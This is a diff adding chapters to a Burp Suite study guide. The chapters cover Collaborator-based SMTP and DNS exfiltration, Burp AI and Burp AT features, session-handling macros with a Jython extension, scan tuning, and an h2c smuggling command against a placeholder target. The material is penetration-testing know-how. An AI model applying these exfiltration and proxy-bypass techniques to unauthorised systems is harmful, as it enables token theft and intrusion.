+SMTP exfiltration via Collaborator:
+  The Collaborator service also runs SMTP/SMTPS listeners. Anywhere an
+  application sends email to an address you control, the message lands in
+  Collaborator — including the content. Practical use: password-reset /
+  invitation / "share" flows. Put your Collaborator address (e.g.
+  anything@<your-id>.oastify.com — Collaborator accepts mail for its
+  subdomains) into a forgot-password or invite-user field; the application
+  sends the reset email to Collaborator, and the reset token/link appears
+  in the recorded SMTP interaction. Same principle as DNS exfil: the
+  channel is the application's own outbound mail, and the token is read
+  from the Collaborator interaction, not from any response.
+
+Long exfil chains and triage notes:
+  - Chunking: base64/hex-encode, split into ≤63-char labels, one lookup
+    per chunk, reassemble in order (number the chunks in the label, e.g.
+    01.<chunk>.collab — chunk numbering is standard practice for
+    multi-lookup exfiltration).
+  - DNS Analyzer BApp (SEC Consult): with 20+ Collaborator DNS interactions
+    it computes a Kaminsky status (POOR/GOOD/GREAT) from source-port and
+    DNS-ID standard deviation, direction bias, and port-difference bits —
+    relevant when assessing the target's DNS resolver weakness itself.
+  - Triage reminder: DNS-only hits are weak evidence (a proxy or mail
+    gateway in the chain may have resolved the name); an HTTP(S) hit
+    carrying method + headers is strong evidence. One fresh payload per
+    input, record request + timestamp, poll, inspect, repeat with a new
+    payload, correlate with the app's processing, then establish impact.
+  - AI note (2026.11): AI explanations are now available on Collaborator
+    DNS interactions via Burp AT.
+```
+
+## 33. Burp AI (real, Professional 2025.2+)
+
+Burp AI is real. PortSwigger introduced it in Burp Suite Professional 2025.2 (release 2025.2.3) as "a powerful set of AI features designed to enhance your security testing workflow" — available only in Professional. It does NOT replace the tester; it augments manual work. All AI features are fully optional (Settings > AI → tick "Disable AI features"). Every AI-powered tool or extension interaction deducts AI credits from your balance — 10,000 free AI credits on signup, equivalent to $5 worth of AI requests. Credits belong to one user, cannot be shared or pooled across a team, unused credits expire 12 months after purchase, and your balance can briefly go below zero because Burp checks it before each request and deducts afterwards. As of release 2026.11, Explainer, Burp AI in Repeater, and Explore Issue now create tasks in Burp AT (the credit-balance button moved to Burp AT → Usage menu → Configure), and AI explanations are available in more locations, including HTTP editors, WebSocket message editors, Scanner issue advisories, and Collaborator DNS interactions.
+
+```
+The documented feature set (PortSwigger docs, verified July–Oct 2026):
+  1. Explore Issue — autonomously investigates vulnerabilities identified
+     by Burp Scanner, like a human pentester: attempting exploits,
+     identifying additional attack vectors, building proof-of-concept
+     payloads, mapping escalation paths, and summarizing findings so you
+     can validate and demonstrate impact. Click Explore issue in Burp AT
+     on a scan issue's Advisory tab; Burp AT opens and starts
+     investigating automatically using the issue details and evidence as
+     context. Existing Burp AI explore tasks remain on the Dashboard.
+     Cost (third-party estimate): 400–1,000 AI credits per run
+     (about €0.20–€0.50) — Explore Issue spends credits faster than
+     Explainer.
+  2. Explainer — highlight any part of a Repeater message and get an
+     AI-generated explanation of headers, cookies, JavaScript functions,
+     or other components, without leaving Burp. In 2026.11: select text,
+     right-click → Explain selected text; the explanation appears in a
+     Burp AT task.
+  3. Burp AI in Repeater — run your own prompts against a Repeater tab,
+     e.g. to analyze a request or suggest next steps. In 2026.11 this is
+     replaced by Explore messages from Repeater: with a Repeater tab open,
+     click Explore request in Burp AT to open the prompt dialog.
+  4. AI-enhanced scanning — starts with Broken Access Control
+     false-positive reduction: Burp enhances Broken Access Control checks
+     by filtering out false positives before reporting them. (DAST:
+     AI-enhanced scanning automatically investigates issues found during
+     a scan to see if they can be reproduced and exploited, using evidence
+     from Burp Scanner to plan targeted validation steps, then displays
+     results on the issue detail page with an impact analysis and manual
+     reproduction steps.)
+  5. AI-powered recorded login sequences — Burp generates recorded login
+     sequences automatically, saving setup time and eliminating human error.
+  6. AI-powered extensions via the Montoya API — enhance existing
+     extensions with AI. Enable per extension: Extensions > Installed >
+     Use AI. AI use is disabled for extensions by default.
+  7. AI-powered custom actions in Repeater — adds AI analysis to the
+     custom actions you run on HTTP messages.
+  8. AI Bambda Generator (BApp Store) — drafts a Bambda from a
+     plain-English description using Burp AI (needs Burp AI credits).
+
+Burp AT — the agentic layer:
+  Burp AT is agentic AI driving Burp's own tools (public beta in
+  Professional; available in Burp Suite DAST Enterprise Edition since the
+  November 5, 2026 announcement, bringing autonomous tests for web
+  applications and APIs, including tenant, authorization, and
+  business-logic issues). PortSwigger's enterprise page distinguishes
+  agentic penetration testing from vulnerability scanning as complementary
+  coverage. The official PortSwigger MCP Server BApp connects an external
+  AI client to Burp (listener binding, tool approvals, configuration-edit
+  tools).
+
+Privacy warning — the part that matters for client work:
+  Burp AI sends selected data to PortSwigger's infrastructure. Practical
+  rules: built-in AI, an extension using the Montoya AI API, and an
+  external assistant connected through MCP are three different systems —
+  review each separately; Explore Issue is active exploration that can
+  attempt to leverage an issue, access sensitive data, discover more
+  surface, and identify escalation paths — use synthetic lab data only
+  unless explicitly approved; an explanation is not verification of a
+  vulnerability; AI false-positive reduction requires correct role,
+  session, and expected-policy context; inspect every action AI proposes
+  before it runs; never enable AI features on a client engagement without
+  checking the engagement's data-handling rules first.
+```
+
+## 34. Advanced session handling: macros, token refresh, anti-CSRF
+
+Modern apps issue short-lived tokens, CSRF tokens, or re-authenticate mid-flow, so a naively replayed Intruder/Repeater request goes stale. Session handling rules built from macros replay a recorded sequence automatically before or during another tool's requests, substituting the freshly captured token/cookie so long automated runs do not die on the first expired session.
+
+```
+How rules work (structure):
+  A session handling rule has three parts: Scope (which tools and URLs it
+  applies to), Conditions/actions (what to do), Order (rules run top to
+  bottom). Find them under Settings → Sessions → Session handling rules.
+  Actions:
+  Use cookies from Burp's cookie jar   – keep the session cookie updated
+                                        across tools
+  Set a specific cookie or parameter value – insert a known token
+  Check session is valid               – detect an expired session by
+                                        looking at a response
+  Run a macro                          – perform a login or fetch a fresh token
+  Run a post-request macro             – do something after each request,
+                                        e.g. refresh
+  Invoke a Burp extension              – custom signing, header computation
+  Burp keeps a cookie jar of cookies seen in traffic from Proxy, Scanner,
+  Repeater, etc. By default the jar updates from Proxy and Scanner; a
+  session rule can enable it for Intruder or Repeater so those tools use
+  the latest cookie automatically.
+
+Macro with regex extraction (the standard pattern):
+  Macro Recorder (Settings → Sessions → Macros → Add), pick requests
+  from proxy history, e.g.:
+    Request 1: GET  /login            → extract hidden field csrf_token="(.*?)"
+    Request 2: POST /login            → username=tester1 & password=****** & csrf_token=<from request 1>
+    Result:    302 → /dashboard and Set-Cookie: sid=... (new session cookie goes in the cookie jar)
+  In the macro editor you configure parameters: which values to take from
+  the PREVIOUS response (e.g. the CSRF token from the form, extracted with
+  a regular expression or by name) and which to take from the macro's
+  original request. Test the macro in the editor to see the final response
+  shows a logged-in page.
+
+  Session rule to use it:
+    1. Add rule → action "Run a macro" → select the login macro.
+    2. Add action "Check session is valid" → condition looks at a response
+       for a logged-in marker (e.g. the text "Log out" or "My account").
+    3. If invalid → run the macro, then retry the request. If still invalid
+       after the macro, Burp can stop the scan — this protects you from
+       testing a login page for an hour.
+
+  CSRF token refresh macro:
+    1. Recorder → record the login + navigate-to-page sequence.
+    2. Define macro that GETs the page, extracts the CSRF token via regex.
+    3. Set the macro to run before every Intruder/Scanner request.
+    4. Map extracted token to the csrf_token parameter.
+  Multi-step auth (OTP apps, consent screens): chain macros — step 1 gets
+  session, step 2 submits OTP, step 3 completes flow.
+
+Token refresh flow (OAuth/JWT-heavy apps):
+  1. Macro: POST /auth/refresh with the refresh-token, extract access_token
+     from the response (regex or JSON).
+  2. Session-handling rule: "run macro before request" on scope,
+     "update header Authorization: Bearer $token".
+  3. Now Intruder/Scanner run for hours without a 401 cascade.
+  For OAuth/JWT heavy apps, combine session handling with the JWT Editor
+  extension: macro re-fetches the token, JWT Editor signs it, Intruder
+  uses the fresh signed token. Keeps attack payloads from dying mid-run.
+
+The hard case — per-request token inside an XML/SOAP body:
+  Scenario: a web service API where every endpoint except login required a
+  session token in the SOAP body; a fresh id was issued for each request,
+  and a wrong session id logged the user out. Burp does not support setting
+  values of XML parameters in Scanner mode, and the token changed with
+  every request — so they wrote a Jython session-handling extension:
+```python
+from burp import IBurpExtender
+from burp import ISessionHandlingAction
+from burp import IParameter
+import re
+
+class BurpExtender(IBurpExtender, ISessionHandlingAction):
+    def registerExtenderCallbacks(self, callbacks):
+        self._callbacks = callbacks
+        self._helpers = callbacks.getHelpers()
+        callbacks.setExtensionName("Webservice session token extractor and repeater")
+        callbacks.registerSessionHandlingAction(self)
+        return
+
+    def performAction(self, currentRequest, macroItems):
+        requestInfo = self._helpers.analyzeRequest(currentRequest)
+        headers = requestInfo.getHeaders()
+        cookieList = self._callbacks.getCookieJarContents()
+        msgBody = currentRequest.getRequest()[requestInfo.getBodyOffset():]
+        m_response = macroItems[0].getResponse()
+        macro_response = self._helpers.analyzeResponse(m_response)
+        macro_response_body = self._helpers.bytesToString(m_response[macro_response.getBodyOffset():])
+        sess_id = re.findall(r'<sessionId>(.*)</sessionId>', macro_response_body)
+        msg = self._helpers.bytesToString(msgBody)
+        msg = re.sub(r'(<sessionId>).*(</sessionId>)', r'\1' + "".join(sess_id) + r'\2', msg)
+        msgBody = self._helpers.stringToBytes(msg)
+        message = self._helpers.buildHttpMessage(headers, msgBody)
+        currentRequest.setRequest(message)
+        return
+```
+  Setup steps:
+  1. Burp configured with Jython standalone jar (2.7b1 recommended).
+  2. Save the code as a .py file, load the extension in Burp.
+  3. Load Custom Logger or Logger++ to see the actual requests the
+     Scanner sends (they do not appear in Proxy history).
+  4. Create a session handling macro that performs the login request.
+  5. Configure a session handling rule: Rule action → Add → "Run a macro"
+     → select the macro → select the last option "After running the macro
+     invoke a Burp Extension Handler" → choose
+     "web-service session token extractor and repeater".
+  6. Scope tab: deselect all tools except Scanner, suite scope.
+  7. Send the request to Intruder first, clear preselected insertion
+     points, add your own fuzzing points (avoid selecting the session id —
+     it will be overwritten), then right-click → "active scan defined
+     insertion point".
+  Caveat: every request is accompanied by another login request, so the
+  request count doubles — a test needing 100 requests makes 200. Expect
+  a slow scan.
+
+  Bonus trick from the same article (SOAP-UI through Burp): SOAP-UI could
+  not make an SSL request because Burp's CA was not in Java's cert store
+  ("Peer not authenticated"). Fix: Proxy → Options → Proxy Listeners
+  (Edit) → Request Handling → select Force use of SSL; then in SOAP-UI
+  change the endpoint from https to http, port 443
+  (e.g. soap action host:443/?WSDL) and it works.
+```
+
+## 35. Advanced scan config: SPAs, recorded logins, crawler tuning
+
+```
+SPAs and modern JavaScript apps (PortSwigger best practices):
+  - For ALL SPAs: set Crawling > Crawl strategy to "Most complete".
+  - For SPAs that use fragments (#): also set Crawling > Discovery logic >
+    "Application uses fragments for routing" to Yes.
+  - If coverage is your priority: choose "Balanced" or "Deep" preset
+    scan configurations.
+  - Static modern web apps: pick a preset by scan frequency —
+    Lightweight, Fast, Balanced, or Deep.
+  - Static legacy web apps (no JavaScript, simple auth):
+    set Crawling > Crawl strategy to "Fastest"; activate the toggle for
+    Embedded Browser > "Stop the embedded browser using the GPU".
+  - To reduce scan time: adjust Crawling > Crawl limits > Maximum crawl time.
+    (The example settings described have a crawl duration of 2h 30m.)
+  Burp's crawler depends on application behaviour and configuration;
+  achieving comprehensive coverage requires explicit scope rules,
+  authentication setup, and crawl-limit tuning — default settings may not
+  reach all endpoints without tuning. Your project requires testing
+  JS-heavy SPAs where the crawler must follow browser-observed navigation,
+  form interactions, and fragment-routed paths using an embedded Chromium
+  browser.
+
+Scope for SPAs/APIs:
+  Scope settings control which URLs Burp Scanner can crawl and audit; only
+  in-scope URLs are scanned. If you scan an app with a backend API (such
+  as an SPA), add the API host to the scope. For simple cases use URL
+  prefixes (simple mode); for complex scenarios (specific paths, port
+  ranges) use regex patterns (Advanced mode).
+
+Authentication and recorded logins:
+  - Simple login forms (single-step HTML, no redirect to out-of-scope
+    domains such as SSO): use standard login credentials.
+  - Recorded login sequences: for SSO and complex authentication flows.
+    PortSwigger recommends using a recorded login sequence even for sites
+    that use simple username/password auth — recorded logins enable the
+    pre-scan check to confirm authentication is working and provide
+    troubleshooting, and support the status checker, which makes scans
+    faster and deeper.
+  - Only ONE login mechanism per scan: if both credentials and a recorded
+    sequence are supplied, Burp uses the recorded login (credentials are
+    ignored). Application logins apply to crawling; you cannot specify
+    them for "Audit selected items" scans (these do not crawl).
+
+  Status checker (configure when you add a recorded login):
+    The status checker looks in your specified URL for confirmation that
+    only appears if you are logged in. It enables the scanner to maintain
+    authentication efficiently, making scans much faster and deeper.
+    Confirmation text options: plain text, XPath, or CSS selectors.
+    Examples:
+      Plain text:   Welcome back
+      CSS selector: a[href="/account"]
+      XPath:        //button[text()='Log out']
+    CSS selectors are generally shorter — prefer CSS when both are available.
+    Find them in browser DevTools: right-click element → Inspect →
+    right-click highlighted code → Copy > Copy selector.
+
+  Validating recorded logins:
+    1. Click Pre-scan check at the top of the Site page.
+    2. Expand the results → Recorded logins tab → Review replay.
+
+  Speed rules:
+    - Burp's browser replays login actions multiple times during a scan —
+      do not include unnecessary steps in the sequence.
+    - Use static authentication headers or cookies if possible.
+    - Make sure user accounts allow multiple concurrent logins.
+    - MFA without a fallback static account or fixed code cannot be
+      reliably handled in unattended scans; recorded logins may block
+      or slow scans.
+
+Crawler tuning (practitioner steps):
+  1. Target tab → right-click a host in the site map → Spider this host.
+  2. Use default configuration first; review scope → OK.
+  3. Customizing for deep mapping (defaults miss AJAX calls, form
+     submissions, parameter-driven navigation):
+     - Project options → Spider → Advanced.
+     - Increase Maximum link depth (e.g. 6) to explore nested directories.
+     - Enable Process forms to submit dummy values automatically.
+     - Set Number of threads to 10 for faster crawling (beware of rate limiting).
+     - Add custom headers (e.g. Authorization: Bearer <token>) under
+       Spider → Advanced → Custom request headers.
+     - Define login credentials (form-based or NTLM) so the crawler can
+       access authenticated areas.
+     - For API endpoints: add an in-scope URL prefix like
+       https://target.com/api/ under Target → Scope → Add URL.
+     - For a React app with /graphql, force the crawler to include POST
+       requests: Spider → Advanced → Submit forms/requests → Include POST.
+
+Throttling and accuracy trade-offs:
+  - Faster crawling (more threads, "Fastest" strategy) = more coverage per
+    hour but more noise, more rate-limiting, and more risk of breaking the
+    target or getting blocked; slower ("Most complete"/"Deep") = better
+    coverage of JS-heavy flows but long runtimes (2h30m crawl in
+    PortSwigger's example).
+  - Every recorded-login replay costs time; static headers/cookies are the
+    fast path when safe.
+  - Intruder resource pools: limit concurrent requests (50–100/sec normally;
+    1 concurrent when the app locks accounts) — same principle applies to
+    scan throttling.
+  - A scan that lost its session silently tests nothing after the login page
+    — always check the login state in the scan log (pre-scan check) before
+    believing a clean result.
+```
+
+## 36. Other advanced techniques
+
+```
+H2C smuggling (cleartext HTTP/2 upgrade):
+  Exploits the HTTP/2 cleartext (h2c) upgrade path to bypass front-end
+  proxies that only inspect HTTP/1.1 — the upgrade request smuggles an h2c
+  connection straight to the back-end. Tooling: h2csmuggler.py
+  (python3 h2csmuggler.py -x https://TARGET/ http://TARGET/admin).
+
+Burp MCP Server BApp — external AI clients driving Burp:
+  The official PortSwigger MCP Server extension connects an external AI
+  client to Burp, exposing Burp tools (including Collaborator payload
+  generation/polling) as MCP tools. Review before enabling: listener
+  binding, tool approvals, configuration-edit tools. Distinct from built-in
+  Burp AI and from Montoya AI extensions — three different systems with
+  separate data-flow and permission reviews.
+
+Java custom scan checks via Montoya API (2025.9+):
+  Release 2025.9 added custom scan checks written in Java through the
+  Montoya API — a step beyond BChecks' BSL language: full Java, full
+  Montoya access (scanner, Collaborator, Intruder APIs). The Bambda
+  Workshop's Exercise C is the entry point; the Montoya api.scanner()
+  registration calls are the same ones documented for extensions.
+
+Sequencer at scale for token entropy:
+  Pull 10k tokens (session ID, password-reset token, CSRF), measure entropy
+  in Sequencer. Anything below ~64 bits effective entropy is
+  brute-forceable. The v3 note covers Sequencer hands-on; the 10k-sample /
+  64-bit rule is the professional threshold.
+```
+
 ## Sources I learned from
 
 - James Kettle, "HTTP Desync Attacks: Request Smuggling Reborn", PortSwigger Research — portswigger.net/research
@@ -2221,3 +3297,37 @@ Sequencer:
 - ybugs.me, "Mastering OAuth Attacks: A Deep Dive into PortSwigger Labs"
 - Hackers Manifest, "gRPC Pentesting" — hackersmanifest.com
 - BreachLine, "JWT Attack Chains for Security Teams"
+
+- James Kettle, "HTTP/2: The Sequel is Always Worse", PortSwigger Research, 2021 (updated 2025-09-03) — portswigger.net/research/http2
+- James Kettle, "HTTP/1.1 Must Die: The Desync Endgame", PortSwigger Research, 2025
+- James Kettle, "Browser-Powered Desync Attacks", PortSwigger Research
+- PortSwigger Web Security Academy, "Advanced request smuggling" — portswigger.net/web-security/request-smuggling/advanced
+- PortSwigger Web Security Academy, "Response queue poisoning" — portswigger.net/web-security/request-smuggling/advanced/response-queue-poisoning
+- blogs.jsmon.sh, "HTTP/2 Request Smuggling: Why H2.CL, H2.TE, and Browser Desync Still Pay", 2026-05-27
+- inphusecnotes, "http2-request-smuggling" cheatsheet
+- PortSwigger, "Bambda Workshop | Burp, But Yours" — portswigger.net/burp-but-yours/bambda-workshop/
+- PortSwigger, "Filtering the site map with scripts" (docs, updated 2026-11-20)
+- cyberpath-hq.com, "Mastering Burp Suite Bambdas", 2024-09-19
+- WarnHack, "Burp Suite Bambdas: Filter Traffic and Find Endpoints Faster"
+- HackTricks, "DOM Invader" — desecurity.github.io/hacktricks
+- PortSwigger, "Testing for client-side prototype pollution" (DOM Invader docs, updated 2026-12-02)
+- Cobalt, "A Pentester's Guide to Prototype Pollution Attacks", 2023-01-02
+- SkillMD, "Exploiting Prototype Pollution in JavaScript"
+- PortSwigger Web Security Academy, "Prototype pollution"
+- Yusuf AlMahmeed, "Blind OS Command Injection with Out-of-Band Data Exfiltration", 2026-10-10
+- Portelcore Docs, "FIELD MANUAL 4.1: OUT-OF-BAND (OOB) EXFILTRATION"
+- Grasp, "Out-of-Band SQLi: Data Exfiltration via DNS/HTTP"
+- PortSwigger, 2025.2.3 and 2026.11 release notes
+- PortSwigger blog, "Welcome to the next generation of Burp Suite: elevate your testing with Burp AI", 2025-03-31
+- PortSwigger, "AI features in Burp Suite DAST" (docs, updated 2026-12-02)
+- codeant.ai, "Burp AT and Burp AI in 2026: Features, Pricing, Limits"
+- Preemptive Cyber Security, "AI Pentesting, Part 8: Burp Suite AI"
+- penligent.ai, "Burp AI and Burp AT: Desktop Workflows, Enterprise Autonomy and Evidence"
+- uprootsecurity.com, "Burp AI: Features, Credits & Pricing Explained (2026)"
+- NotSoSecure, "Pentesting Web Service with anti CSRF token using BurpPro"
+- TutorialsCenter, "Session Handling Rules and Macros"
+- PortSwigger, "Best practices for scanning" (DAST docs, updated 2026-12-02)
+- PortSwigger, "Using recorded logins" (DAST docs, updated 2026-12-02)
+- PortSwigger, "Configuring application logins" (Professional docs, updated 2026-12-02)
+- Undercode Testing, "Master Burp Suite Web Scanner & Crawler"
+- Zaira Labs, "Burp Suite: Interactive HTTP proxy and automated web vulnerability scanner"
